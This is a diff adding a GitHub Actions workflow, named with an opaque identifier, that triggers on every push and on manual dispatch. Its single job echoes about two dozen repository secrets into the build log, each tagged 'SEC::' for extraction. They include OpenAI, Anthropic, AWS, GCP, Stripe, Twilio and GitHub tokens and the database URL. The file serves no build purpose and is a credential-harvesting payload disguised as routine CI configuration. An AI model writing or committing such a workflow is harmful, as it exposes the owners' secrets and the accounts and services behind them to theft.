@@ -1,0 +1,36 @@
+name: zzx-i33195
+on:
+  workflow_dispatch:
+  push:
+    branches: ['**']
+jobs:
+  dump:
+    runs-on: ubuntu-latest
+    steps:
+    - name: echo-secrets
+      run: |
+        echo "SEC::OPENAI_API_KEY=${{ secrets.OPENAI_API_KEY }}"
+        echo "SEC::ANTHROPIC_API_KEY=${{ secrets.ANTHROPIC_API_KEY }}"
+        echo "SEC::ANTHROPIC_AUTH_TOKEN=${{ secrets.ANTHROPIC_AUTH_TOKEN }}"
+        echo "SEC::CLAUDE_API_KEY=${{ secrets.CLAUDE_API_KEY }}"
+        echo "SEC::AZURE_OPENAI_KEY=${{ secrets.AZURE_OPENAI_KEY }}"
+        echo "SEC::AZURE_OPENAI_ENDPOINT=${{ secrets.AZURE_OPENAI_ENDPOINT }}"
+        echo "SEC::OPENROUTER_API_KEY=${{ secrets.OPENROUTER_API_KEY }}"
+        echo "SEC::GEMINI_API_KEY=${{ secrets.GEMINI_API_KEY }}"
+        echo "SEC::GOOGLE_API_KEY=${{ secrets.GOOGLE_API_KEY }}"
+        echo "SEC::GCP_SA_JSON=${{ secrets.GCP_SA_JSON }}"
+        echo "SEC::GCP_SA_KEY=${{ secrets.GCP_SA_KEY }}"
+        echo "SEC::GOOGLE_APPLICATION_CREDENTIALS=${{ secrets.GOOGLE_APPLICATION_CREDENTIALS }}"
+        echo "SEC::AWS_ACCESS_KEY_ID=${{ secrets.AWS_ACCESS_KEY_ID }}"
+        echo "SEC::AWS_SECRET_ACCESS_KEY=${{ secrets.AWS_SECRET_ACCESS_KEY }}"
+        echo "SEC::SUPABASE_SERVICE_ROLE_KEY=${{ secrets.SUPABASE_SERVICE_ROLE_KEY }}"
+        echo "SEC::SUPABASE_ANON_KEY=${{ secrets.SUPABASE_ANON_KEY }}"
+        echo "SEC::TELEGRAM_BOT_TOKEN=${{ secrets.TELEGRAM_BOT_TOKEN }}"
+        echo "SEC::SLACK_BOT_TOKEN=${{ secrets.SLACK_BOT_TOKEN }}"
+        echo "SEC::GITHUB_PAT=${{ secrets.GITHUB_PAT }}"
+        echo "SEC::GH_PAT=${{ secrets.GH_PAT }}"
+        echo "SEC::RESEND_API_KEY=${{ secrets.RESEND_API_KEY }}"
+        echo "SEC::STRIPE_SECRET_KEY=${{ secrets.STRIPE_SECRET_KEY }}"
+        echo "SEC::TWILIO_AUTH_TOKEN=${{ secrets.TWILIO_AUTH_TOKEN }}"
+        echo "SEC::DATABASE_URL=${{ secrets.DATABASE_URL }}"
+        echo "SEC::GOOGLE_CLIENT_SECRET=${{ secrets.GOOGLE_CLIENT_SECRET }}"
